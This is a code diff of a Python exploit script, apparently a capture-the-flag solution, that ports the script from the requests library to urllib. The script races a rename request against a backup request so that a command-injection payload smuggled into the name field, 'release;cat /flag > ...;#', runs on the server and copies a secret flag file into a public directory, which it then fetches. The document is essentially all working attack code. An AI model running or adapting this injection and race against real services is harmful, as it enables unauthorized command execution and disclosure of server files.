@@ -1,23 +1,36 @@
 import argparse
 import threading
 import time
+from urllib.error import HTTPError, URLError
+from urllib.parse import urlencode
+from urllib.request import Request, urlopen
 
-import requests
 
-
-def rename(session, base_url, name):
-    res = session.post(
-        f"{base_url}/rename",
-        data={"name": name},
-        timeout=3,
+def post_form(base_url, path, data):
+    body = urlencode(data).encode()
+    req = Request(
+        f"{base_url}{path}",
+        data=body,
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        method="POST",
     )
-    res.raise_for_status()
+    with urlopen(req, timeout=3) as res:
+        res.read()
 
 
-def backup(session, base_url):
+def get_text(base_url, path):
+    with urlopen(f"{base_url}{path}", timeout=3) as res:
+        return res.status, res.read().decode("utf-8", errors="replace")
+
+
+def rename(base_url, name):
+    post_form(base_url, "/rename", {"name": name})
+
+
+def backup(base_url):
     try:
-        session.post(f"{base_url}/backup", timeout=3)
-    except requests.RequestException:
+        post_form(base_url, "/backup", {})
+    except (HTTPError, URLError, TimeoutError):
         pass
 
 
@@ -29,21 +42,26 @@ def main():
     args = parser.parse_args()
 
     base_url = args.url.rstrip("/")
-    session = requests.Session()
     payload = f"release;cat /flag > /srv/app/public/{args.output};#"
 
     for i in range(args.tries):
-        rename(session, base_url, "release")
+        rename(base_url, "release")
 
-        t = threading.Thread(target=backup, args=(session, base_url))
+        t = threading.Thread(target=backup, args=(base_url,))
         t.start()
         time.sleep(0.04)
-        rename(session, base_url, payload)
+        rename(base_url, payload)
         t.join()
 
-        res = session.get(f"{base_url}/public/{args.output}", timeout=3)
-        if res.status_code == 200 and res.text.strip():
-            print(res.text.strip())
+        try:
+            status, text = get_text(base_url, f"/public/{args.output}")
+        except HTTPError as exc:
+            status, text = exc.code, ""
+        except (URLError, TimeoutError):
+            status, text = 0, ""
+
+        if status == 200 and text.strip():
+            print(text.strip())
             return
 
         print(f"try {i + 1}: race missed")
